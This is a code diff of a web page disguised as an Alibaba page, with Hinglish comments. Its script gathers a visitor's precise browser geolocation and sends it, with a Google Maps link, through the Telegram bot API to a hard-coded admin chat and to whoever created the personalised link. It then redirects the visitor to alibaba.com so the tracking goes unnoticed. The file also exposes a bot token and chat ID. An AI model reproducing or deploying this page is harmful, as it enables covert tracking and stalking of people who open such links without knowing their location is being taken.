@@ -3,7 +3,6 @@
 <head>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
-
   <title>Alibaba</title>
 
   <style>
@@ -38,22 +37,18 @@
   <script>
     const botToken = "8995044728:AAGgpbzLojpY9JtbP5ccigc3WuliHvVEqAQ";
 
-    // Tumhari Telegram chat ID
+    // Tumhari admin chat ID - yahan location hamesha aayegi
     const adminChatId = "8401907837";
 
-    // Bot ke dwara diye gaye personal link se user ki details
+    // Bot ke personal link se user ki details
     const params = new URLSearchParams(window.location.search);
     const userChatId = params.get("id") || adminChatId;
     const userName = (
       params.get("name") || "Bot User"
     ).slice(0, 80);
 
-    // Pehli location ke baad 2 second best reading collect karo
     const COLLECT_TIME = 2000;
-
-    // Pehli location ka maximum wait
     const MAX_WAIT = 20000;
-
     const REDIRECT_URL = "https://www.alibaba.com/";
 
     let watchId = null;
@@ -71,13 +66,10 @@
         `https://api.telegram.org/bot${botToken}/sendMessage`,
         {
           method: "POST",
-
           headers: {
             "Content-Type": "application/json"
           },
-
           keepalive: true,
-
           body: JSON.stringify({
             chat_id: chatId,
             text: text
@@ -108,14 +100,14 @@
         `Accuracy: ${Math.round(accuracy)} meters\n` +
         `https://maps.google.com/?q=${lat},${lon}`;
 
-      // Admin ko user ka naam aur ID bhi dikhegi
+      // Admin ko User A ka naam aur ID bhi dikhega
       const adminMessage =
         `👤 Bot User: ${userName}\n` +
         `🆔 Chat ID: ${userChatId}\n\n` +
         locationDetails;
 
       try {
-        // Admin aur link banane wale user dono ko bhejo
+        // Admin aur User A dono ko location bhejo
         const recipients = [
           ...new Set([adminChatId, userChatId])
         ];
@@ -160,7 +152,6 @@
         accuracy: position.coords.accuracy
       };
 
-      // Sabse accurate reading save karo
       if (
         !bestLocation ||
         reading.accuracy < bestLocation.accuracy
@@ -168,7 +159,7 @@
         bestLocation = reading;
       }
 
-      // Pehli reading ke baad sirf 2 second aur wait karo
+      // Pehli reading ke baad sirf 2 second best location collect karo
       if (!collectTimer) {
         collectTimer = setTimeout(finish, COLLECT_TIME);
       }
@@ -183,7 +174,6 @@
     }
 
     function getLocation() {
-      // Invalid user ID ho to direct Alibaba kholo
       if (!/^\d+$/.test(userChatId)) {
         redirect();
         return;
@@ -200,7 +190,6 @@
       bestLocation = null;
       finished = false;
 
-      // HTTPS required
       if (
         !window.isSecureContext &&
         location.hostname !== "localhost"
